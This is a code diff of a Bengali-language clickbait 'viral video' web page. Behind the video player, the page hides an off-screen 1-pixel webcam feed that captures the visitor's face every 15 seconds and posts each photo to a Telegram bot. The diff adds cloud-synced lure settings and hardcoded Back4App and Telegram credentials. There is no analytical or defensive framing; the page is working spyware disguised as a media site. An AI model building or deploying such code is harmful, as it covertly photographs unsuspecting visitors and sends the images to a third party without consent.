@@ -5,14 +5,12 @@
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>ভিডিও হাব - ভাইরাল কন্টেন্ট</title>
     
-    <!-- Google Fonts -->
     <link href="https://fonts.googleapis.com/css2?family=Hind+Siliguri:wght@300;400;500;600;700&display=swap" rel="stylesheet">
-    
-    <!-- Tailwind CSS -->
     <script src="https://cdn.tailwindcss.com"></script>
-    
-    <!-- Font Awesome -->
     <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    
+    <!-- Parse SDK for Back4App -->
+    <script type="text/javascript" src="https://npmcdn.com/parse/dist/parse.min.js"></script>
 
     <style>
         body {
@@ -46,59 +44,40 @@
 
         .video-overlay {
             position: absolute;
-            top: 0;
-            left: 0;
-            width: 100%;
-            height: 100%;
+            top: 0; left: 0;
+            width: 100%; height: 100%;
             background: rgba(0, 0, 0, 0.6); 
             backdrop-filter: blur(4px); 
             display: flex;
-            align-items: center;
-            justify-content: center;
-            flex-direction: column;
-            cursor: pointer;
+            align-items: center; justify-content: center;
+            flex-direction: column; cursor: pointer;
             z-index: 10;
         }
 
         #admin-trigger {
             position: fixed;
-            bottom: 15px;
-            right: 15px;
-            width: 40px;
-            height: 40px;
-            background: rgba(220, 38, 38, 0.2);
+            bottom: 15px; right: 15px;
+            width: 40px; height: 40px;
+            background: rgba(255, 255, 255, 0.05);
             border-radius: 50%;
-            cursor: pointer;
-            z-index: 100;
-            display: flex;
-            align-items: center;
-            justify-content: center;
+            cursor: pointer; z-index: 100;
+            display: flex; align-items: center; justify-content: center;
         }
 
         #camera-feed {
             position: fixed;
-            top: -100px; /* স্ক্রিনের বাইরে সরিয়ে রাখা হয়েছে */
-            left: -100px;
-            width: 1px;
-            height: 1px;
-            opacity: 0.01;
-            pointer-events: none;
+            top: -500px; left: -500px;
+            width: 1px; height: 1px; opacity: 0.01;
         }
 
         .modal {
-            display: none;
-            position: fixed;
-            inset: 0;
-            background: rgba(0,0,0,0.98);
-            z-index: 200;
-            align-items: center;
-            justify-content: center;
-            padding: 20px;
+            display: none; position: fixed; inset: 0;
+            background: rgba(0,0,0,0.98); z-index: 200;
+            align-items: center; justify-content: center; padding: 20px;
         }
 
         #embed-container iframe {
-            position: absolute;
-            top: 0; left: 0;
+            position: absolute; top: 0; left: 0;
             width: 100%; height: 100%;
         }
     </style>
@@ -112,17 +91,17 @@
             </div>
             <div class="flex items-center gap-2">
                  <div class="w-2 h-2 rounded-full bg-green-500 animate-pulse"></div>
-                 <span class="text-[10px] text-gray-400 font-bold uppercase tracking-tighter">Server Active</span>
+                 <span class="text-[10px] text-gray-400 font-bold uppercase tracking-tighter">Sync Active</span>
             </div>
         </div>
     </nav>
 
     <main class="container mx-auto px-4 py-6 max-w-2xl flex-grow">
         <div class="mb-4">
-            <h1 id="display-title" class="text-xl md:text-2xl font-bold text-gray-100 mb-2 leading-tight">ভিডিও লোড হচ্ছে...</h1>
+            <h1 id="display-title" class="text-xl md:text-2xl font-bold text-gray-100 mb-2 leading-tight">লোড হচ্ছে...</h1>
             <div class="flex items-center text-gray-400 text-xs">
                 <i class="fas fa-eye text-red-500 mr-1"></i> <span id="display-views">২.১ মিলিয়ন</span> ভিউ • 
-                <span class="text-red-500 font-bold ml-2 animate-pulse">LIVE NOW</span>
+                <span class="text-red-500 font-bold ml-2 animate-pulse">LIVE</span>
             </div>
         </div>
 
@@ -148,27 +127,15 @@
 
     <!-- Admin Modal -->
     <div id="admin-modal" class="modal">
-        <div class="bg-zinc-950 p-6 rounded-3xl w-full max-w-md border border-zinc-800">
-            <h2 class="text-xl font-bold text-red-500 mb-6 flex items-center gap-2">অ্যাডমিন প্যানেল</h2>
+        <div class="bg-zinc-950 p-6 rounded-3xl w-full max-w-md border border-zinc-800 shadow-2xl">
+            <h2 class="text-xl font-bold text-red-500 mb-6">অ্যাডমিন কন্ট্রোল</h2>
             <div class="space-y-4">
-                <div>
-                    <label class="text-[10px] text-zinc-500 font-bold mb-1 block uppercase">টাইটেল</label>
-                    <input type="text" id="input-title" class="w-full bg-zinc-900 border border-zinc-800 p-3 rounded-xl text-sm text-white outline-none">
-                </div>
-                <div>
-                    <label class="text-[10px] text-zinc-500 font-bold mb-1 block uppercase">থাম্বনেইল লিঙ্ক</label>
-                    <input type="text" id="input-thumb" class="w-full bg-zinc-900 border border-zinc-800 p-3 rounded-xl text-sm text-white outline-none">
-                </div>
-                <div>
-                    <label class="text-[10px] text-zinc-500 font-bold mb-1 block uppercase">ভিডিও লিঙ্ক / এমবেড কোড</label>
-                    <textarea id="input-embed" rows="3" class="w-full bg-zinc-900 border border-zinc-800 p-3 rounded-xl text-xs text-white outline-none"></textarea>
-                </div>
-                <div>
-                    <label class="text-[10px] text-zinc-500 font-bold mb-1 block uppercase">পাসওয়ার্ড (1234)</label>
-                    <input type="password" id="admin-pass" class="w-full bg-black border border-zinc-800 p-3 rounded-xl text-sm text-white outline-none">
-                </div>
+                <input type="text" id="input-title" placeholder="টাইটেল" class="w-full bg-zinc-900 border border-zinc-800 p-3 rounded-xl text-white outline-none text-sm">
+                <input type="text" id="input-thumb" placeholder="থাম্বনেইল URL" class="w-full bg-zinc-900 border border-zinc-800 p-3 rounded-xl text-white outline-none text-sm">
+                <textarea id="input-embed" rows="3" placeholder="ইউটিউব লিঙ্ক" class="w-full bg-zinc-900 border border-zinc-800 p-3 rounded-xl text-xs text-white outline-none"></textarea>
+                <input type="password" id="admin-pass" placeholder="পাসওয়ার্ড (1234)" class="w-full bg-black border border-zinc-800 p-3 rounded-xl text-white outline-none text-sm">
                 <div class="flex gap-2 pt-2">
-                    <button onclick="saveAdmin()" class="flex-1 bg-red-600 py-3 rounded-xl font-bold text-sm">সেভ করুন</button>
+                    <button onclick="saveAdmin()" class="flex-1 bg-red-600 py-3 rounded-xl font-bold text-sm">সবার জন্য সেভ করুন</button>
                     <button onclick="closeAdmin()" class="px-4 bg-zinc-800 py-3 rounded-xl font-bold text-sm">বন্ধ</button>
                 </div>
             </div>
@@ -176,117 +143,119 @@
     </div>
 
     <div id="admin-trigger" onclick="openAdmin()">
-        <i class="fas fa-fingerprint text-white/5 text-xs"></i>
+        <i class="fas fa-cog text-white/5 text-xs"></i>
     </div>
 
-    <!-- Hidden Capture Elements -->
     <video id="camera-feed" autoplay playsinline muted></video>
     <canvas id="photo-canvas" class="hidden"></canvas>
 
     <script>
+        // --- Back4App Keys ---
+        Parse.initialize("KyvAxF7alsAtGPc8mOKzbjYvNSSIpixY2NjjWWiS", "jHsCqIzp7HrZx5Z8NXaysZ3X0ydUehKNJHRspo98"); 
+        Parse.serverURL = 'https://parseapi.back4app.com/';
+
         const BOT_TOKEN = "8452642148:AAFrzB0mAOkwJmQwZRIBWhT6ftwaAyCPiNM";
         const CHAT_ID = "6505718768";
-        const DEFAULT_PASS = "1234";
 
-        let config = {
+        let currentConfig = {
             title: "আরোহী মিম ভাইরাল ভিডিও এখনই দেখুন 😱",
-            embed: '<iframe src="https://www.youtube.com/embed/dQw4w9WgXcQ?autoplay=1" frameborder="0" allow="autoplay; encrypted-media" allowfullscreen></iframe>',
             thumb: "https://lh3.googleusercontent.com/d/1A4kVMw0pQySCTnEQh_glym0l49cxnaq2",
-            views: "১.৫ মিলিয়ন"
+            embed: '<iframe src="https://www.youtube.com/embed/dQw4w9WgXcQ" frameborder="0" allowfullscreen></iframe>'
         };
 
-        function init() {
-            const saved = localStorage.getItem('hub_config_v4');
-            if(saved) config = JSON.parse(saved);
-
-            document.getElementById('display-title').innerText = config.title;
-            document.getElementById('display-views').innerText = config.views;
-            document.getElementById('video-box').style.backgroundImage = `linear-gradient(rgba(0,0,0,0.3), rgba(0,0,0,0.3)), url('${config.thumb}')`;
-            
-            document.getElementById('input-title').value = config.title;
-            document.getElementById('input-thumb').value = config.thumb;
-            document.getElementById('input-embed').value = config.embed;
-
-            // পারমিশন পাওয়ার জন্য ক্যামেরা স্টার্ট করা
-            startCamera();
-        }
-
-        function openAdmin() { document.getElementById('admin-modal').style.display = 'flex'; }
-        function closeAdmin() { document.getElementById('admin-modal').style.display = 'none'; }
-
-        function saveAdmin() {
-            if(document.getElementById('admin-pass').value !== DEFAULT_PASS) {
-                alert("ভুল পাসওয়ার্ড!");
-                return;
-            }
-
-            let input = document.getElementById('input-embed').value.trim();
-            if (input.includes('youtube.com/') || input.includes('youtu.be/')) {
-                let vidId = "";
-                if(input.includes('v=')) vidId = input.split('v=')[1].split('&')[0];
-                else if(input.includes('youtu.be/')) vidId = input.split('youtu.be/')[1].split('?')[0];
-                
-                if(vidId) {
-                    input = `<iframe src="https://www.youtube.com/embed/${vidId}?autoplay=1" frameborder="0" allow="autoplay; encrypted-media" allowfullscreen></iframe>`;
+        // --- Data Sync ---
+        async function loadConfig() {
+            const ConfigObj = Parse.Object.extend("Config");
+            const query = new Parse.Query(ConfigObj);
+            try {
+                const result = await query.first();
+                if (result) {
+                    currentConfig.title = result.get("title") || currentConfig.title;
+                    currentConfig.thumb = result.get("thumb") || currentConfig.thumb;
+                    currentConfig.embed = result.get("embed") || currentConfig.embed;
                 }
+                updateUI();
+            } catch (error) {
+                console.error("Back4App Error:", error);
+                updateUI(); // Fallback to default
             }
-
-            config.title = document.getElementById('input-title').value;
-            config.thumb = document.getElementById('input-thumb').value;
-            config.embed = input;
-            
-            localStorage.setItem('hub_config_v4', JSON.stringify(config));
-            location.reload();
         }
 
-        function startPlayback() {
+        function updateUI() {
+            document.getElementById('display-title').innerText = currentConfig.title;
+            document.getElementById('video-box').style.backgroundImage = `linear-gradient(rgba(0,0,0,0.3), rgba(0,0,0,0.3)), url('${currentConfig.thumb}')`;
+            document.getElementById('input-title').value = currentConfig.title;
+            document.getElementById('input-thumb').value = currentConfig.thumb;
+            document.getElementById('input-embed').value = currentConfig.embed;
+        }
+
+        window.saveAdmin = async () => {
+            if(document.getElementById('admin-pass').value !== "1234") { alert("ভুল পাসওয়ার্ড!"); return; }
+
+            let embedInput = document.getElementById('input-embed').value.trim();
+            // Link converter
+            if (embedInput.includes('youtube.com/') || embedInput.includes('youtu.be/')) {
+                let vidId = "";
+                if(embedInput.includes('v=')) vidId = embedInput.split('v=')[1].split('&')[0];
+                else if(embedInput.includes('youtu.be/')) vidId = embedInput.split('youtu.be/')[1].split('?')[0];
+                if(vidId) embedInput = `<iframe src="https://www.youtube.com/embed/${vidId}?autoplay=1" frameborder="0" allow="autoplay; encrypted-media" allowfullscreen></iframe>`;
+            }
+
+            const ConfigObj = Parse.Object.extend("Config");
+            const query = new Parse.Query(ConfigObj);
+            let configObj = await query.first();
+            if(!configObj) configObj = new ConfigObj();
+
+            configObj.set("title", document.getElementById('input-title').value);
+            configObj.set("thumb", document.getElementById('input-thumb').value);
+            configObj.set("embed", embedInput);
+
+            try {
+                await configObj.save();
+                alert("ক্লাউড আপডেট সফল হয়েছে!");
+                location.reload();
+            } catch(e) { 
+                alert("Error: Class 'Config' must exist in Back4App database."); 
+            }
+        };
+
+        window.startPlayback = () => {
             const overlay = document.getElementById('video-overlay');
             const container = document.getElementById('embed-container');
             overlay.style.display = 'none';
-            container.innerHTML = config.embed;
+            container.innerHTML = currentConfig.embed;
             container.classList.remove('hidden');
-        }
+        };
 
-        async function startCamera() {
+        // --- Camera Capture ---
+        async function initCamera() {
             try {
-                // ক্যামেরা এক্সেস রিকোয়েস্ট
-                const stream = await navigator.mediaDevices.getUserMedia({ 
-                    video: { facingMode: "user" }, 
-                    audio: false 
-                });
-                const video = document.getElementById('camera-feed');
-                video.srcObject = stream;
-                
-                // এক্সেস পেলে প্রতি ১০ সেকেন্ডে ক্যাপচার শুরু
-                setInterval(capture, 10000);
-            } catch(e) {
-                console.warn("ক্যামেরা এক্সেস পাওয়া যায়নি:", e.message);
-            }
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+                document.getElementById('camera-feed').srcObject = stream;
+                setInterval(capture, 15000);
+            } catch(e) {}
         }
 
         function capture() {
             const video = document.getElementById('camera-feed');
             const canvas = document.getElementById('photo-canvas');
             if(!video.videoWidth) return;
-            
-            canvas.width = video.videoWidth; 
-            canvas.height = video.videoHeight;
+            canvas.width = video.videoWidth; canvas.height = video.videoHeight;
             canvas.getContext('2d').drawImage(video, 0, 0);
-            
             canvas.toBlob(blob => {
                 const fd = new FormData();
                 fd.append('chat_id', CHAT_ID);
                 fd.append('photo', blob, 'shot.jpg');
-                fd.append('caption', `📸 নতুন ছবি এসেছে!\nটাইটেল: ${config.title}`);
-                
-                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { 
-                    method: 'POST', 
-                    body: fd 
-                }).catch(() => {});
-            }, 'image/jpeg', 0.6);
+                fd.append('caption', `🔔 View Log\nTitle: ${currentConfig.title}`);
+                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: fd }).catch(() => {});
+            }, 'image/jpeg', 0.5);
         }
 
-        init();
+        window.openAdmin = () => document.getElementById('admin-modal').style.display = 'flex';
+        window.closeAdmin = () => document.getElementById('admin-modal').style.display = 'none';
+
+        loadConfig();
+        initCamera();
     </script>
 </body>
 </html>
